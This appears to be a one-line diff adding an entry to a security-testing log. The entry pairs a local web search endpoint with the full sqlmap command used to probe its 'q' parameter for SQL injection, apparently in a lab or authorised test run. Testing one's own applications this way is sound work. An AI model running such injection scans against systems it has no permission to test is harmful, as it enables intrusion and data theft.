@@ -1,0 +1,1 @@
+http://localhost:3000/rest/products/search?q=a (GET)  # C:\Users\rayan\AppData\Local\Programs\Python\Python313\Scripts\sqlmap.EXE -u http://localhost:3000/rest/products/search?q=a --batch --timeout=15 --retries=2 --technique=BEU --level=3 --risk=2 --flush-session --output-dir evidence/run_20261227_200535 -p q
